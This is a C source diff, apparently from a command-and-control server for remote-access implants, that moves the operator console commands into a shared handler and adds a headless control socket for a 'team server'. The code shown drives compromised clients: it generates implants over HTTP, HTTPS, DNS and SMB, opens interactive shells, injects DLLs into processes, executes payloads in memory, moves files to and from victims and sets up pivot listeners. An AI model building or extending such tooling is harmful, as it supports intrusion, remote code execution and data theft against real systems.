+                if (clients[i] && clients[i]->id &&
+                    strcmp(clients[i]->id, rm_id) == 0) {
+                    cmd_printf("[REMOVE] Removing client %s\n", rm_id);
+                    registry_remove_all_for_client(i);
+                    if (clients[i]->level <= 1 &&
+                        clients[i]->conn && clients[i]->trans) {
+                        clients[i]->trans->close(clients[i]->conn);
+                    }
+                    clients[i]->conn = NULL;
+                    clients[i]->status = "dead";
+                    free_dead_client_slot(clients[i]);
+                    clients[i] = NULL;
+                    found = 1;
+                    break;
+                }
+            }
+            pthread_mutex_unlock(&clients_collection_mutex);
+
+            if (!found) cmd_printf("[ERROR] Client %s not found\n", rm_id);
+            else {
+                char ev[256];
+                snprintf(ev, sizeof(ev), "session_removed:%s", rm_id);
+                ctrl_push_event(ev);
+            }
+        }
+
+    } else if (strcmp(command, "help") == 0) {
+        print_help_commands();
+
+    } else {
+        cmd_printf("Unknown command\n");
+    }
 }
 
 /* =========================================================================
  * main
  *
  * Entry point. Inits libsodium, loads server key, connects to MongoDB,
- * runs the operator command loop via readline.
+ * starts control socket, runs the operator command loop via readline.
  * ====================================================================== */
 int main(int argc, char const *argv[]) {
+    /* check for --headless flag (used when Go team server spawns us) */
+    int headless = 0;
+    const char *sock_path = "/tmp/dragon.sock";
+    for (int i = 1; i < argc; i++) {
+        if (strcmp(argv[i], "--headless") == 0)
+            headless = 1;
+        else if (strcmp(argv[i], "--socket") == 0 && i + 1 < argc)
+            sock_path = argv[++i];
+    }
+
     if (set_mongodb_connection() != EXIT_SUCCESS) {
         fprintf(stderr, "Failed to connect to MongoDB\n");
         exit(EXIT_FAILURE);
@@ -2995,10 +4335,36 @@ int main(int argc, char const *argv[]) {
     pthread_create(&beacon_thread, NULL, check_inactive_client, NULL);
     pthread_detach(beacon_thread);
 
-    char *input;
-    char  command[2048];
     profile_save_default(PROFILE_CONF_PATH);
     profile_reload();
+
+    /* start the control socket so the team server can connect */
+    if (ctrl_start(sock_path, handle_command) != 0) {
+        fprintf(stderr, "Failed to start control socket on %s\n", sock_path);
+        exit(EXIT_FAILURE);
+    }
+    printf("[CTRL] control socket listening on %s\n", sock_path);
+
+    if (headless) {
+        /* headless mode: no interactive prompt, just wait for signals */
+        printf("[CTRL] running in headless mode (no interactive prompt)\n");
+        fflush(stdout);
+        sigset_t waitset;
+        sigemptyset(&waitset);
+        sigaddset(&waitset, SIGINT);
+        sigaddset(&waitset, SIGTERM);
+        sigprocmask(SIG_BLOCK, &waitset, NULL);
+        int sig;
+        sigwait(&waitset, &sig);
+        printf("\n[CTRL] received signal %d, shutting down...\n", sig);
+        ctrl_stop();
+        destroy_db_connection();
+        return 0;
+    }
+
+    /* interactive mode: normal readline prompt */
+    char *input;
+    char  command[2048];
     print_help_commands();
 
     while (1) {
@@ -3013,418 +4379,11 @@ int main(int argc, char const *argv[]) {
 
         if (command[0] == '\0') continue;
 
-        if (strncmp(command, "start", 5) == 0) {
-            char lname[32] = {0}, proto[32] = {0};
-            int  port = 0;
-            int sn = sscanf(command, "start %31s %31s %d", lname, proto, &port);
-            if (strcmp(proto, "smb") == 0) {
-                printf("[ERROR] SMB listeners run on clients only (use stlistener)\n");
-            } else if (sn == 3) {
-                profile_reload();
-                if (strcmp(proto, "http") == 0)
-                    http_server_set_paths(g_profile.http_path_data,
-                                          g_profile.http_path_hs);
-                else if (strcmp(proto, "https") == 0)
-                    https_server_set_paths(g_profile.http_path_data,
-                                           g_profile.http_path_hs);
-                else if (strcmp(proto, "dns") == 0)
-                    dns_server_set_domain(g_profile.dns_domain);
-                if (start_listen_on_port(lname, proto, port, &g_profile) != 0)
-                    printf("Failed to start listener\n");
-            } else {
-                printf("Usage: start <name> <proto> <port>\n");
-            }
-        } else if (strncmp(command, "stop ", 5) == 0 && strncmp(command, "stop_", 5) != 0) {
-            char stop_name[32];
-            if (sscanf(command, "stop %31s", stop_name) == 1) {
-                stop_listen_on_port(stop_name);
-            } else {
-                printf("Usage: stop <name>\n");
-            }
-
-        } else if (strcmp(command, "list") == 0) {
-            list_listeners();
-
-        } else if (strcmp(command, "clients") == 0) {
-            list_clients();
-
-        } else if (strncmp(command, "send", 4) == 0) {
-            int  port, level;
-            char target_id[ID_LEN] = {0};
-            char *rest = command + 4;
-            while (*rest == ' ') rest++;
-            port = strtol(rest, &rest, 10);
-            while (*rest == ' ') rest++;
-            level = strtol(rest, &rest, 10);
-            while (*rest == ' ') rest++;
-            int id_len = 0;
-            while (id_len < ID_LEN-1 && *rest && *rest != ' ')
-                target_id[id_len++] = *rest++;
-            target_id[id_len] = '\0';
-            while (*rest == ' ') rest++;
-            if (port && level && *rest)
-                send_command_to_client(port, level, target_id, rest);
-            else
-                printf("Usage: send <port> <level> <id> <cmd>\n");
-
-        } else if (strncmp(command, "shell", 5) == 0) {
-            int  port, level;
-            char id[ID_LEN];
-            if (sscanf(command, "shell %d %d %40s",
-                        &port, &level, id) == 3)
-                interactive_shell(port, level, id);
-
-        } else if (strncmp(command, "shell_dll", 9) == 0) {
-            int  port, pid, level;
-            char dll_path[256];
-            if (sscanf(command, "shell_dll %d %d %255s %d",
-                        &port, &pid, dll_path, &level) == 4)
-                send_dll_to_client(port, pid, dll_path, level);
-
-        } else if (strncmp(command, "stlistener", 10) == 0) {
-            int  port, level, listener_port = 0;
-            char transport_type[16] = {0};
-            char name[32] = {0};
-            char id[ID_LEN] = {0};
-            int n = sscanf(command,
-                        "stlistener %d %d %40s %31s %d %15s",
-                        &port, &level, id, name,
-                        &listener_port, transport_type);
-            if (n == 6) {
-                send_start_listener_to_client(port, level, id, listener_port, transport_type, name);
-            } else if (n == 4 && strcmp(name, "smb") != 0) {
-                /* check if 5th token is "smb" */
-                char maybe_proto[16] = {0};
-                if (sscanf(command, "stlistener %*d %*d %*s %*s %15s", maybe_proto) == 1
-                    && strcmp(maybe_proto, "smb") == 0) {
-                    send_start_listener_to_client(port, level, id, 445, "smb", name);
-                } else {
-                    printf("Usage: stlistener <port> <level> <id> <name> <lport> <proto>\n");
-                    printf("       stlistener <port> <level> <id> <name> smb\n");
-                }
-            } else {
-                printf("Usage: stlistener <port> <level> <id> <name> <lport> <proto>\n");
-                printf("       stlistener <port> <level> <id> <name> smb\n");
-            }
-
-        } else if (strncmp(command, "stop_listener", 13) == 0) {
-            int  port, level;
-            char id[ID_LEN] = {0};
-            char name[32] = {0};
-            if (sscanf(command, "stop_listener %d %d %40s %31s",
-                        &port, &level, id, name) == 4) {
-                send_stop_listener_to_client(port, level, id, name);
-            } else {
-                printf("Usage: stop_listener <port> <level> <id> <name>\n");
-            }
-
-        } else if (strncmp(command, "listlisteners", 13) == 0) {
-            char client_id[ID_LEN];
-            int  level, port;
-            if (sscanf(command, "listlisteners %d %d %40s",
-                        &port, &level, client_id) == 3)
-                send_req_listeners(port, level, client_id);
-            else
-                printf("Usage: listlisteners <port> <level> <id>\n");
-
-        } else if (strncmp(command, "listroutes", 10) == 0) {
-            char client_id[ID_LEN];
-            int  level, port;
-            if (sscanf(command, "listroutes %d %d %40s",
-                        &port, &level, client_id) == 3)
-                send_req_routes(port, level, client_id);
-            else
-                printf("Usage: listroutes <port> <level> <id>\n");
-
-            } else if (strncmp(command, "uploads", 7) == 0) {
-                int  port = 0, level = 0;
-                char id[ID_LEN] = {0};
-                char lpath[512] = {0};
-                char rpath[512] = {0};
-
-                char *rest = command + 7;
-                while (*rest == ' ') rest++;
-                port = (int)strtol(rest, &rest, 10);
-                while (*rest == ' ') rest++;
-                level = (int)strtol(rest, &rest, 10);
-                while (*rest == ' ') rest++;
-
-                int i = 0;
-                while (*rest && *rest != ' ' && i < ID_LEN - 1)
-                    id[i++] = *rest++;
-                id[i] = '\0';
-                while (*rest == ' ') rest++;
-
-                int li = 0;
-                if (*rest == '\'') {
-                    rest++;
-                    while (*rest && *rest != '\'' && li < 511) lpath[li++] = *rest++;
-                    if (*rest == '\'') rest++;
-                } else {
-                    while (*rest && *rest != ' ' && li < 511) lpath[li++] = *rest++;
-                }
-                lpath[li] = '\0';
-                while (*rest == ' ') rest++;
-
-                int ri = 0;
-                if (*rest == '\'') {
-                    rest++;
-                    while (*rest && *rest != '\'' && ri < 511) rpath[ri++] = *rest++;
-                    if (*rest == '\'') rest++;
-                } else {
-                    while (*rest && *rest != ' ' && ri < 511) rpath[ri++] = *rest++;
-                }
-                rpath[ri] = '\0';
-
-                if (port && level && id[0] && lpath[0] && rpath[0])
-                    send_file_to_client(port, level, id, lpath, rpath);
-                else
-                    printf("Usage: uploads <port> <level> <id> <local_path> <remote_path>\n");
-        } else if (strncmp(command, "downloads", 9) == 0) {
-            int  port = 0, level = 0;
-            char id[ID_LEN] = {0};
-            char rpath[512] = {0};
-            char lpath[512] = {0};
-
-            char *rest = command + 9;
-            while (*rest == ' ') rest++;
-            port = (int)strtol(rest, &rest, 10);
-            while (*rest == ' ') rest++;
-            level = (int)strtol(rest, &rest, 10);
-            while (*rest == ' ') rest++;
-
-            int i = 0;
-            while (*rest && *rest != ' ' && i < ID_LEN - 1)
-                id[i++] = *rest++;
-            id[i] = '\0';
-            while (*rest == ' ') rest++;
-
-            int ri = 0;
-            if (*rest == '\'') {
-                rest++;
-                while (*rest && *rest != '\'' && ri < 511) rpath[ri++] = *rest++;
-                if (*rest == '\'') rest++;
-            } else {
-                while (*rest && *rest != ' ' && ri < 511) rpath[ri++] = *rest++;
-            }
-            rpath[ri] = '\0';
-            while (*rest == ' ') rest++;
-
-            int li = 0;
-            if (*rest == '\'') {
-                rest++;
-                while (*rest && *rest != '\'' && li < 511) lpath[li++] = *rest++;
-                if (*rest == '\'') rest++;
-            } else {
-                while (*rest && *rest != ' ' && li < 511) lpath[li++] = *rest++;
-            }
-            lpath[li] = '\0';
-
-            if (port && level && id[0] && rpath[0] && lpath[0])
-                send_file_download_request(port, level, id, rpath, lpath);
-            else
-                printf("Usage: downloads <port> <level> <id> <remote_path> <local_path>\n");
-        } else if (strncmp(command, "execmem", 7) == 0) {
-            int  port = 0, level = 0;
-            char id[ID_LEN] = {0};
-            char lpath[512] = {0};
-    
-            char *rest = command + 7;
-            while (*rest == ' ') rest++;
-            port = (int)strtol(rest, &rest, 10);
-            while (*rest == ' ') rest++;
-            level = (int)strtol(rest, &rest, 10);
-            while (*rest == ' ') rest++;
-    
-            int i = 0;
-            while (*rest && *rest != ' ' && i < ID_LEN - 1)
-                id[i++] = *rest++;
-            id[i] = '\0';
-            while (*rest == ' ') rest++;
-    
-            int li = 0;
-            if (*rest == '\'') {
-                rest++;
-                while (*rest && *rest != '\'' && li < 511) lpath[li++] = *rest++;
-                if (*rest == '\'') rest++;
-            } else {
-                while (*rest && *rest != ' ' && li < 511) lpath[li++] = *rest++;
-            }
-            lpath[li] = '\0';
-            while (*rest == ' ') rest++;
-    
-            if (port && level && id[0] && lpath[0])
-                send_exec_memory(port, level, id, lpath, *rest ? rest : NULL);
-            else
-                printf("Usage: execmem <port> <level> <id> <local_path> [args]\n");
-        } else if (strncmp(command, "generate", 8) == 0) {
-            char transport[16] = {0};
-            char ip[256] = {0};
-            char father_id[ID_LEN] = {0};
-            int level = 0, port = 0;
-
-            char listener_name[32] = {0};
-            int n = sscanf(command, "generate %15s %d %255s %d %40s %31s",
-                           transport, &level, ip, &port, father_id, listener_name);
-            int is_smb = (strcmp(transport, "smb") == 0);
-
-            if (is_smb && level <= 1) {
-                printf("[ERROR] SMB is multi-level only (level >= 2)\n");
-                printf("Usage: generate smb <level> <father_ip> <father_id>\n");
-
-            } else if (is_smb && n < 3) {
-                printf("Usage: generate smb <level> <father_ip> <father_id>\n");
-
-            } else if (is_smb) {
-                /* "generate smb 2 10.0.0.5 father_abc"
-                 *  sscanf matched 4+ tokens: ip is correct,
-                 *  but &port ate father_id — re-parse the 4th token */
-                char re_fid[ID_LEN] = {0};
-                sscanf(command, "generate %*s %*d %*s %40s %31s", re_fid, listener_name);
-                strncpy(father_id, re_fid, sizeof(father_id) - 1);
-                port = 445;
-
-                if (!father_id[0]) {
-                    printf("Usage: generate smb <level> <father_ip> <father_id> <listener_name>\n");
-                } else {
-                    profile_reload();
-                    malleable_profile_t prof = g_profile;
-                    int found_father = 0;
-                    pthread_mutex_lock(&clients_collection_mutex);
-                    for (int i = 0; i < MAX_CLIENTS; i++) {
-                        if (clients[i] && clients[i]->id &&
-                            strcmp(clients[i]->id, father_id) == 0) {
-                            RemoteListener *rl = clients[i]->remote_listeners;
-                            while (rl) {
-                                if (strcmp(rl->name, listener_name) == 0) {
-                                    prof = rl->profile;
-                                    printf("[GENERATE] using listener profile \"%s\" from %s\n",
-                                           listener_name, father_id);
-                                    found_father = 1;
-                                    break;
-                                }
-                                rl = rl->next;
-                            }
-                            if (!found_father && clients[i]->profile_received) {
-                                prof = clients[i]->profile;
-                                printf("[WARN] no listener \"%s\" for %s, fallback to 0x50 profile\n",
-                                       listener_name, father_id);
-                                found_father = 1;
-                            }
-                            break;
-                        }
-                    }
-                    pthread_mutex_unlock(&clients_collection_mutex);
-                    if (!found_father)
-                        printf("[WARN] father %s not found, using current profile\n",
-                               father_id);
-
-                    if (strcmp(transport, "dns") == 0 &&
-                        (prof.dns_domain[0] == '\0' ||
-                         strcmp(prof.dns_domain, "c2.example.com") == 0))
-                        printf("[WARN] DNS domain not set in %s\n", PROFILE_CONF_PATH);
-
-                    profile_dump(&prof);
-                    generate_client(transport, level, "0.0.0.0", 0, ip, port, listener_name, &prof);
-                }
-
-            } else if (n < 4) {
-                printf("Usage:\n");
-                printf("  generate <transport> <level> <ip> <port> <listener_name>\n");
-                printf("  generate <transport> <level> <father_ip> <father_port> <father_id> <listener_name>\n");
-                printf("  generate smb <level> <father_ip> <father_id> <listener_name>\n");
-                printf("Examples:\n");
-                printf("  generate https 1 192.168.1.100 8080\n");
-                printf("  generate https 2 192.168.1.50 4447 father_id\n");
-                printf("  generate smb 2 192.168.1.50 father_id\n");
-                printf("\nProfile loaded from %s (edit before generate)\n", PROFILE_CONF_PATH);
-
-            } else {
-                profile_reload();
-                malleable_profile_t prof = g_profile;
-
-                if (level == 1) {
-                    ListeningSocket *found = NULL;
-                    pthread_mutex_lock(&list_mutex);
-                    ListeningSocket *ls = head_listeners;
-                    while (ls) {
-                        if (strcmp(ls->name, listener_name) == 0 && ls->active) {
-                            found = ls;
-                            break;
-                        }
-                        ls = ls->next;
-                    }
-                    pthread_mutex_unlock(&list_mutex);
-                    if (found) {
-                        prof = found->profile;
-                        printf("[GENERATE] using profile from listener \"%s\"\n", listener_name);
-                    } else
-                        printf("[WARN] no active listener \"%s\", using current profile\n",
-                               listener_name);
-                } else {
-                    if (father_id[0]) {
-                        int found_father = 0;
-                        pthread_mutex_lock(&clients_collection_mutex);
-                        for (int i = 0; i < MAX_CLIENTS; i++) {
-                            if (clients[i] && clients[i]->id &&
-                                strcmp(clients[i]->id, father_id) == 0) {
-                                RemoteListener *rl = clients[i]->remote_listeners;
-                                while (rl) {
-                                    if (strcmp(rl->name, listener_name) == 0) {
-                                        prof = rl->profile;
-                                        printf("[GENERATE] using listener profile \"%s\" from %s\n",
-                                               listener_name, father_id);
-                                        found_father = 1;
-                                        break;
-                                    }
-                                    rl = rl->next;
-                                }
-                                if (!found_father && clients[i]->profile_received) {
-                                    prof = clients[i]->profile;
-                                    printf("[WARN] no listener \"%s\" for %s, fallback to 0x50 profile\n",
-                                           listener_name, father_id);
-                                    found_father = 1;
-                                }
-                                break;
-                            }
-                        }
-                        pthread_mutex_unlock(&clients_collection_mutex);
-                        if (!found_father)
-                            printf("[WARN] father %s not found, using current profile\n",
-                                   father_id);
-                    } else
-                        printf("[WARN] no father_id given for L%d, using current profile\n",
-                               level);
-                }
-
-                if (strcmp(transport, "dns") == 0 &&
-                    (prof.dns_domain[0] == '\0' ||
-                     strcmp(prof.dns_domain, "c2.example.com") == 0))
-                    printf("[WARN] DNS domain not set in %s\n", PROFILE_CONF_PATH);
-
-                profile_dump(&prof);
-
-                if (level == 1)
-                    generate_client(transport, level, ip, port, "0.0.0.0", 0, listener_name, &prof);
-                else
-                    generate_client(transport, level, "0.0.0.0", 0, ip, port, listener_name, &prof);
-            }
-        } else if (strcmp(command, "profile_init") == 0) {
-            profile_save_default(PROFILE_CONF_PATH);
-
-        } else if (strcmp(command, "profile_reload") == 0) {
-            profile_reload();
-            if (g_profile_loaded)
-                profile_dump(&g_profile);
-
-        } else if (strcmp(command, "profile") == 0) {
-            if (g_profile_loaded)
-                profile_dump(&g_profile);
-            else
-                printf("[PROFILE] not loaded. Run 'profile init' to create it.\n");
-        } else if (strcmp(command, "listeners") == 0) {
-                registry_list_all();
-        }else if (strncmp(command, "exit", 4) == 0) {
+        /* exit is the only command handled here, everything else
+         * goes through handle_command which is shared with the
+         * control socket. Lock the mutex so they never run at
+         * the same time. */
+        if (strncmp(command, "exit", 4) == 0) {
             pthread_mutex_lock(&list_mutex);
             while (head_listeners) {
                 ListeningSocket *ls = head_listeners;
@@ -3432,20 +4391,17 @@ int main(int argc, char const *argv[]) {
                 ls->active = 0;
                 if (ls->trans && ls->trans->close_listener)
                     ls->trans->close_listener(ls->handle);
-                free(ls);
+                /* ls is freed by its listener_thread on exit */
             }
             pthread_mutex_unlock(&list_mutex);
             printf("Exiting...\n");
             break;
-
-        } else if (strcmp(command, "help") == 0) {
-            print_help_commands();
-
-        } else {
-            printf("Unknown command\n");
         }
+
+        handle_command(command);
     }
 
+    ctrl_stop();
     destroy_db_connection();
     return 0;
 }
